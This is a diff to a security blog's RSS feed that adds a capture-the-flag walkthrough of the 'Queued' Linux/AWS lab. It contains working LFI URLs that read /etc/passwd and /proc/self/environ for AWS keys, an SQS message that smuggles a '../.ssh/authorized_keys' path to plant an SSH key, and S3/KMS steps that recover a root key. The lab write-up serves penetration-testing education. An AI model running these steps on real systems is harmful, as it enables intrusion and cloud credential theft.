@@ -6,8 +6,184 @@
     <description>Recent content in Ctf on Null Blog</description>
     <generator>Hugo</generator>
     <language>en</language>
-    <lastBuildDate>Tue, 08 Dec 2026 00:00:00 +0000</lastBuildDate>
+    <lastBuildDate>Thu, 10 Dec 2026 00:00:00 +0000</lastBuildDate>
     <atom:link href="https://nvru.github.io/tags/ctf/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>Queued - Walkthrough</title>
+      <link>https://nvru.github.io/walkthrough/hsm/queued/</link>
+      <pubDate>Thu, 10 Dec 2026 00:00:00 +0000</pubDate>
+      <guid>https://nvru.github.io/walkthrough/hsm/queued/</guid>
+      <description>Walkthrough for the Queued lab (Medium Linux / AWS).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Linux</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>Target IP:</strong> <code>98.91.188.215</code></li>
+</ul>
+<p>A small software development company hired you to test their web and cloud security posture. The goal was to obtain an initial foothold and escalate privileges within the EC2 instance running the application. Flags were planted within the EC2 instance and had to be retrieved to demonstrate impact.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<p>I checked the common ports first.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p 22,80,8080 -sC -sV 98.91.188.215 -Pn
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE    SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open     ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.20 (Ubuntu Linux; protocol 2.0)
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   256 42:90:b2:fc:b8:b0:10:56:ae:dd:88:a7:98:8c:8d:12 (ECDSA)
+</span></span><span style="display:flex;"><span>|_  256 32:3f:e6:3f:85:27:e3:3a:c5:c5:ee:fb:d2:ec:92:35 (ED25519)
+</span></span><span style="display:flex;"><span>80/tcp   filtered http
+</span></span><span style="display:flex;"><span>8080/tcp open     http    Werkzeug httpd 3.0.1 (Python 3.12.3)
+</span></span><span style="display:flex;"><span>|_http-title: Nyan CMS \xE2\x99\xA5 Home
+</span></span><span style="display:flex;"><span>|_http-server-header: Werkzeug/3.0.1 Python/3.12.3
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p><img alt="Nmap scan" loading="lazy" src="/images/hsm/queued/01.png"></p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Notes</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1 Ubuntu</td>
+			</tr>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>Filtered</td>
+			</tr>
+			<tr>
+					<td>8080</td>
+					<td>HTTP</td>
+					<td>Werkzeug / Python 3.12.3 (<code>Nyan CMS</code>)</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="web-enumeration">Web Enumeration</h2>
+<p>Port <code>8080</code> served a small CMS.</p>
+<p><img alt="Nyan CMS home" loading="lazy" src="/images/hsm/queued/02.png"></p>
+<p>The home page had an <strong>Editor</strong> button.</p>
+<p><img alt="Editor button" loading="lazy" src="/images/hsm/queued/03.png"></p>
+<p>The editor page showed a <code>Your Files</code> section.</p>
+<p><img alt="Your Files" loading="lazy" src="/images/hsm/queued/04.png"></p>
+<p>Clicking a file used a <code>file</code> parameter.</p>
+<p><img alt="File parameter" loading="lazy" src="/images/hsm/queued/05.png"></p>
+<p>The selected file content was rendered in the page.</p>
+<p><img alt="File content" loading="lazy" src="/images/hsm/queued/06.png"></p>
+<hr>
+<h2 id="lfi">LFI</h2>
+<p>The <code>file</code> parameter looked vulnerable to Local File Inclusion.</p>
+<p>I tested <code>/etc/passwd</code> with path traversal.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://98.91.188.215:8080/editor?file=../../../../../etc/passwd
+</span></span></code></pre></div><p><img alt="LFI /etc/passwd traversal" loading="lazy" src="/images/hsm/queued/07.png"></p>
+<p>Traversal was not required; an absolute path also worked.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://98.91.188.215:8080/editor?file=/etc/passwd
+</span></span></code></pre></div><p><img alt="LFI /etc/passwd absolute" loading="lazy" src="/images/hsm/queued/08.png"></p>
+<p>Besides the default Ubuntu user, there was a local user named <code>gregor</code>.</p>
+<p><img alt="gregor user" loading="lazy" src="/images/hsm/queued/09.png"></p>
+<p>I checked the running process command line through <code>/proc</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://98.91.188.215:8080/editor?file=/proc/self/cmdline
+</span></span></code></pre></div><p>It confirmed the app was running as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/python3 /opt/nyan-cms/app.py
+</span></span></code></pre></div><p><img alt="Process cmdline" loading="lazy" src="/images/hsm/queued/10.png"></p>
+<hr>
+<h2 id="aws-credentials">AWS Credentials</h2>
+<p>Since this was a cloud-hosted app, I also checked the process environment.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://98.91.188.215:8080/editor?file=/proc/self/environ
+</span></span></code></pre></div><p>The environment exposed AWS credentials.</p>
+<p><img alt="AWS credentials in environ" loading="lazy" src="/images/hsm/queued/11.png"></p>
+<p>I configured a local AWS profile with the recovered keys.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws configure --profile queued
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>AWS Access Key ID [None]: REDACTED
+</span></span><span style="display:flex;"><span>AWS Secret Access Key [None]: REDACTED
+</span></span><span style="display:flex;"><span>Default region name [None]: us-east-1
+</span></span><span style="display:flex;"><span>Default output format [None]: json
+</span></span></code></pre></div><p><img alt="aws configure" loading="lazy" src="/images/hsm/queued/12.png"></p>
+<p>Sanity check:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sts get-caller-identity --profile queued | jq
+</span></span></code></pre></div><p><img alt="sts get-caller-identity" loading="lazy" src="/images/hsm/queued/13.png"></p>
+<hr>
+<h2 id="cron-job--sqs-abuse">Cron Job / SQS Abuse</h2>
+<p>I continued enumerating local files through the LFI and found an interesting cron job.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://98.91.188.215:8080/editor?file=/etc/crontab
+</span></span></code></pre></div><p><img alt="crontab" loading="lazy" src="/images/hsm/queued/14.png"></p>
+<p><code>/opt/report.sh</code> was running as <code>gregor</code> every minute.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://98.91.188.215:8080/editor?file=/opt/report.sh
+</span></span></code></pre></div><p><img alt="report.sh" loading="lazy" src="/images/hsm/queued/15.png"></p>
+<p>The script polls an SQS queue for messages. It expects a message body containing a <code>filename</code> and <code>content</code>, then writes the content to <code>/home/gregor/reports/&lt;filename&gt;</code>.</p>
+<p>The important issue: it does not validate the filename. That means the path can be escaped from <code>/home/gregor/reports</code> to another location such as <code>/home/gregor/.ssh/authorized_keys</code>.</p>
+<hr>
+<h2 id="foothold-as-gregor">Foothold as gregor</h2>
+<p>I generated an SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh-keygen -q -N <span style="color:#e6db74">&#39;&#39;</span> -f queued
+</span></span></code></pre></div><p>Then I sent a malicious SQS message that wrote my public key to <code>gregor</code>&rsquo;s <code>authorized_keys</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sqs send-message <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --queue-url https://sqs.us-east-1.amazonaws.com/140910872877/reports <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --message-body <span style="color:#e6db74">&#34;filename=../.ssh/authorized_keys, content=</span><span style="color:#66d9ef">$(</span>cat queued.pub<span style="color:#66d9ef">)</span><span style="color:#e6db74">&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --profile queued
+</span></span></code></pre></div><p><img alt="sqs send-message" loading="lazy" src="/images/hsm/queued/16.png"></p>
+<p>I checked the queue attributes to confirm the message was received.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sqs get-queue-attributes <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --queue-url https://sqs.us-east-1.amazonaws.com/140910872877/reports <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --attribute-names ApproximateNumberOfMessages <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --profile queued
+</span></span></code></pre></div><p><img alt="queue attributes" loading="lazy" src="/images/hsm/queued/17.png"></p>
+<p>After processing, the message count dropped.</p>
+<p><img alt="queue processed" loading="lazy" src="/images/hsm/queued/18.png"></p>
+<p>I logged in over SSH as <code>gregor</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh 98.91.188.215 -i queued -l gregor
+</span></span></code></pre></div><p><img alt="ssh as gregor" loading="lazy" src="/images/hsm/queued/19.png"></p>
+<p><img alt="gregor shell" loading="lazy" src="/images/hsm/queued/20.png"></p>
+<hr>
+<h2 id="post-exploitation">Post-Exploitation</h2>
+<p>I checked sudo permissions, but <code>gregor</code> needed a password.</p>
+<p><img alt="sudo -l" loading="lazy" src="/images/hsm/queued/21.png"></p>
+<p>There were no interesting group memberships.</p>
+<p><img alt="id/groups" loading="lazy" src="/images/hsm/queued/22.png"></p>
+<p>In <code>gregor</code>&rsquo;s home directory there was an <code>.aws</code> directory.</p>
+<p><img alt=".aws directory" loading="lazy" src="/images/hsm/queued/23.png"></p>
+<p>It contained another set of AWS credentials.</p>
+<p><img alt="gregor aws credentials" loading="lazy" src="/images/hsm/queued/24.png"></p>
+<hr>
+<h2 id="s3--kms">S3 / KMS</h2>
+<p>With <code>gregor</code>&rsquo;s AWS credentials, I enumerated S3 buckets.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws s3 ls
+</span></span></code></pre></div><p>There was a <code>backups</code> bucket.</p>
+<p><img alt="s3 ls" loading="lazy" src="/images/hsm/queued/25.png"></p>
+<p>Listing the bucket contents showed an encrypted file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws s3 ls s3://backups-7adfe596
+</span></span></code></pre></div><p><img alt="s3 bucket contents" loading="lazy" src="/images/hsm/queued/26.png"></p>
+<p>I downloaded <code>access.enc</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws s3 cp s3://backups-7adfe596/access.enc /tmp/key
+</span></span></code></pre></div><p><img alt="download access.enc" loading="lazy" src="/images/hsm/queued/27.png"></p>
+<p><img alt="access.enc local" loading="lazy" src="/images/hsm/queued/28.png"></p>
+<p>I followed the <a href="https://docs.aws.amazon.com/kms/latest/developerguide/example_kms_Decrypt_section.html">AWS KMS</a> decrypt documentation and decrypted the blob. The decrypted output was a private SSH key. Since there were no other useful local users besides the default Ubuntu user and root, the obvious target was <code>root</code>.</p>
+<p><img alt="kms decrypt / root key" loading="lazy" src="/images/hsm/queued/29.png"></p>
+<hr>
+<h2 id="root">Root</h2>
+<p>I used the decrypted key to log in as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh 184.195.161.190 -i root.ssh -l root
+</span></span></code></pre></div><p><img alt="ssh as root" loading="lazy" src="/images/hsm/queued/30.png"></p>
+<p><img alt="root flag" loading="lazy" src="/images/hsm/queued/31.png"></p>
+<hr>
+<h2 id="credentials--artifacts">Credentials / Artifacts</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>REDACTED                                                        # AWS creds from /proc/self/environ
+</span></span><span style="display:flex;"><span>gregor                                                          # SSH access via injected authorized_keys
+</span></span><span style="display:flex;"><span>root                                                            # SSH access via KMS-decrypted private key
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:6455efc98c9902567ebaccc61dc17124
+</span></span><span style="display:flex;"><span>root:f33109e01d99d64775459d1dd41d593e
+</span></span></code></pre></div><hr>
+<h2 id="summary">Summary</h2>
+<p>An exposed Nyan CMS editor on port <code>8080</code> was vulnerable to Local File Inclusion, which allowed reading local files such as <code>/etc/passwd</code>, process command line, and process environment. The environment leaked AWS credentials. Local enumeration also revealed a cron job running <code>/opt/report.sh</code> as <code>gregor</code>; the script consumed SQS messages and wrote files using an unsanitized filename, allowing path traversal into <code>~/.ssh/authorized_keys</code>. After gaining SSH access as <code>gregor</code>, another set of AWS credentials led to an S3 backup containing a KMS-encrypted blob. Decrypting it revealed a root SSH key, giving full access to the instance.</p>
+]]></content:encoded>
+    </item>
     <item>
       <title>PivotSmarter - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/pivotsmarter/</link>
